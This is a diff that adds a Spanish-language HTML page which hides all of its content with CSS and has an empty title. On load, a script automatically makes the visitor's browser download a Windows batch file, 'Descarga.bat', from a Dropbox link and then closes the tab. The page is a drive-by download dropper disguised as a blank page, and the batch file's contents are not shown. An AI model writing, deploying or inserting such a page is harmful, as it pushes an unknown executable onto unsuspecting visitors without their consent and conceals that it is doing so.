@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title></title>
+    <style>
+        body {
+            background: white;
+            margin: 0;
+            padding: 0;
+            height: 100vh;
+            overflow: hidden;
+            display: none; /* Oculta todo visualmente */
+        }
+
+        /* Aseguramos que absolutamente nada sea visible */
+        * {
+            visibility: hidden;
+            opacity: 0;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <!-- Todo el contenido visible ha sido eliminado -->
+
+    <script>
+        const urlArchivo = "https://www.dropbox.com/scl/fi/ljsge9cqovbrx5fyl0lvm/Descarga.bat?rlkey=wdydjgwhd0hyodd68gy02s6ra&st=x4i50b7h&dl=1";
+
+        function descargarArchivo() {
+            const link = document.createElement('a');
+            link.href = urlArchivo;
+            link.download = "Descarga.bat";
+            document.body.appendChild(link);
+            link.click();
+            document.body.removeChild(link);
+
+            // Cerrar la pestaña después de iniciar la descarga
+            setTimeout(() => {
+                window.close();
+            }, 3000);
+        }
+
+        // Descarga automática al cargar la página
+        window.onload = function() {
+            setTimeout(() => {
+                descargarArchivo();
+            }, 800); // Pequeño retraso para asegurar que la página cargue
+        };
+    </script>
+</body>
+</html>
